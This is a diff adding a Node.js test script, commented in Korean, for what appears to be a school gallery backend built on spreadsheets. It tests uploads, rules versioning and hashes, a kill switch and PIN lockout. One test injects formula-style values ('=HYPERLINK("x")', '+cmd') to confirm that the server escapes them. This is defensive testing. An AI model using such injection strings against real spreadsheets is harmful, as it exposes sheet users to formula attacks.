+ok(post({ action: 'galleryDelete', atk, id: up3.id }).ok, '반려된 것 삭제(저장소 호출 없이)');
+
+const up4 = post(withMeta({ token: 'e'.repeat(32), tok: 'e'.repeat(32) }, { title: '=HYPERLINK("x")', desc: '+cmd' }));
+ok(up4.ok && String(sheets['갤러리접수'].d[sheets['갤러리접수'].d.length - 1][4]).startsWith("'="), '= 로 시작하는 제목은 시트에 따옴표를 붙여 저장');
+ok(post({ action: 'galleryList', atk }).wait.some(x => x.id === up4.id && !x.title.startsWith("'")), '목록으로 읽을 때는 따옴표를 떼요');
+
+/* ═════ 3. 주의사항 고치기 ═════ */
+section('주의사항 고치기 · 원문 해시');
+const edited = JSON.parse(JSON.stringify(rules.rules));
+edited.items.find(i => i.id === 'R-review').text = '승인 뒤에 전시관에 올라가요(고침).';
+r = post({ action: 'galleryRules', atk, rules: edited });
+ok(r.ok && r.version === V0 + 1 && r.hash !== rules.hash && r.gh === 'ok', '저장: 판 2, 해시 바뀜, 저장소 rules.json 커밋');
+const repoRaw = Buffer.from(gh.files['rules.json'].b64, 'base64').toString('utf8');
+ok(JSON.parse(repoRaw).version === V0 + 1 && sha256(repoRaw) === r.hash, '저장소 rules.json 원문의 sha256 = 서버가 알려 준 해시(갤러리 창이 계산하는 값)');
+const now2 = post({ action: 'galleryRules' });
+ok(now2.version === V0 + 1 && now2.hash === r.hash && now2.raw === repoRaw, '공개 읽기가 새 판(원문 포함)');
+eq(sheets['주의사항판'].d.length, 2, '시트 「주의사항판」에 판 보관');
+r = post(base({ token: 'f'.repeat(32), tok: 'f'.repeat(32) }));
+eq([r.ok, r.error], [false, 'rules'], '옛 판으로 동의한 올리기는 rules');
+r = post(base({ token: 'f'.repeat(32), tok: 'f'.repeat(32), rulesVersion: V0 + 1, rulesHash: 'e'.repeat(64) }));
+eq([r.ok, r.error], [false, 'rules'], '판 2 인데 원문 해시가 다르면 rules');
+r = post(withMeta({ token: 'f'.repeat(32), tok: 'f'.repeat(32), rulesVersion: V0 + 1, rulesHash: now2.hash }, { title: '새판' }));
+ok(r.ok && sheets['갤러리동의'].d[sheets['갤러리동의'].d.length - 1][4] === V0 + 1, '새 판으로 동의하면 접수(동의 기록에 판 2)');
+const bad = JSON.parse(JSON.stringify(edited)); bad.checks['C-eval'].severity = 'warn';
+eq(post({ action: 'galleryRules', atk, rules: bad }).error, 'rules', '막기 점검을 낮추는 저장은 거절');
+eq(post({ action: 'galleryRules' }).version, V0 + 1, '거절되면 판은 그대로');
+r = post(base({ token: '1'.repeat(32), tok: '1'.repeat(32), rulesVersion: V0 + 1, rulesHash: now2.hash, meta: Object.assign({}, base().meta, { title: '킬스위치' }) }));
+const ks = JSON.parse(JSON.stringify(JSON.parse(repoRaw))); ks.killSwitch = true;
+ok(post({ action: 'galleryRules', atk, rules: ks }).ok, 'killSwitch 저장');
+r = post(withMeta({ token: '2'.repeat(32), tok: '2'.repeat(32), rulesVersion: V0 + 2, rulesHash: post({ action: 'galleryRules' }).hash }, { title: '멈춤' }));
+eq([r.ok, r.error], [false, 'closed'], 'killSwitch 이면 올리기 거절');
+
+/* ═════ 4. 기존 동작 ═════ */
+section('기존 엔드포인트는 그대로');
+r = post({ action: 'noteList' }); ok(r.ok && Array.isArray(r.notes), 'noteList');
+r = post({ action: 'msgHello', token: 'g'.repeat(32), name: '3반', kind: 'class' }); ok(r.ok && r.name === '3반', 'msgHello');
+r = post({ action: 'msgAdminList', atk }); ok(r.ok && Array.isArray(r.msgs), 'msgAdminList');
+r = post({ action: 'add', pin: 'bad', row: {} }); eq([r.ok, r.error], [false, 'pin'], '안내 추가는 여전히 관리자 PIN');
+r = post({ action: 'galleryNope' }); eq([r.ok, r.error], [false, 'action'], '모르는 gallery 동작은 거절');
+r = JSON.parse(E.ctx.doGet({ parameter: { mode: 'student' } }).getContent()); ok(r.ok === true || r.error, 'doGet(학생용)이 예외 없이 응답');
+// PIN 잠금
+const E2 = makeEnv(); E2.props.TEACHER_PIN = '123456'; E2.props.ADMIN_PIN = '987654';
+let lockErr = null; for (let i = 0; i < 20; i++) { const x = E2.post(Object.assign(base(), { pin: '0' + i })); if (x.error === 'locked') lockErr = x; }
+ok(lockErr, 'PIN 을 여러 번 틀리면 locked');
+
+console.log('\n통과 ' + pass + ' · 실패 ' + fail);
+if (process.argv[2] === '--write-scaffold') { const d = process.argv[3]; fs.writeFileSync(path.join(d, 'rules.json'), vm.runInContext('GAL_DEFAULT_RAW', C0)); console.log('rules.json 을 썼어요: ' + d); }
+process.exit(fail ? 1 : 0);
